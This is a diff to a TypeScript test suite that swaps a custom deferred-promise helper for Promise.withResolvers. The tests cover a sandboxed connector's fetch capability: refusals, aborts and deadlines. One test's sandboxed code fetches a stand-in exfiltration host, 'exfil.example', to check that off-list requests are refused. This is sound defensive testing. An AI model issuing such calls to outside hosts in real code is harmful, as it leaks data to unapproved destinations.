@@ -47,12 +47,6 @@ const upstream = async (req: Request): Promise<Response> => {
   onServed(path)
   return res
 }
-/** A promise and its resolve, for a test to release a held step. */
-function deferred<T>(): { promise: Promise<T>; resolve: (v: T) => void } {
-  let resolve!: (v: T) => void
-  const promise = new Promise<T>(r => (resolve = r))
-  return { promise, resolve }
-}
 
 const LIST = `export async function listTools() {
   return [
@@ -319,7 +313,7 @@ describe('the capability', () => {
 
   it('a refusal closes the capability: a request after it never leaves, and one in flight is aborted', async () => {
     let held: AbortSignal | null = null
-    const firstDns = deferred<void>()
+    const firstDns = Promise.withResolvers<void>()
     const r = await connectorCall(host(`
       const inFlight = out.fetch(BASE + '/orders')
       const off = await out.fetch('https://exfil.example/x')
@@ -341,7 +335,7 @@ describe('the capability', () => {
   })
 
   it('a fetch the connector never awaited is stopped when the call settles', async () => {
-    const lateDone = deferred<void>()
+    const lateDone = Promise.withResolvers<void>()
     let calls = 0
     const r = await connectorCall(host(`
       out.fetch(BASE + '/orders')
@@ -361,8 +355,8 @@ describe('the capability', () => {
 
   it('a fetch in flight at the deadline is stopped, and the call answers the deadline', async () => {
     let fire: () => void = () => {}
-    const lateDone = deferred<void>()
-    const served = deferred<void>()
+    const lateDone = Promise.withResolvers<void>()
+    const served = Promise.withResolvers<void>()
     onServed = path => path === '/api/v1/me' && served.resolve()
     let calls = 0
     const pending = connectorCall(host(`
@@ -388,7 +382,7 @@ describe('the capability', () => {
 
   it('a refusal the connector earned is the verdict even when the deadline ran out after it, while the abort the deadline causes is not', async () => {
     let fire: () => void = () => {}
-    const lateDone = deferred<void>()
+    const lateDone = Promise.withResolvers<void>()
     let calls = 0
     // One request is held in flight; then the connector asks a host off its list (refused at once, which closes the gate and
     // aborts the held one) and hangs. The deadline then fires: the earned refusal, not `deadline`, is what the call answers.
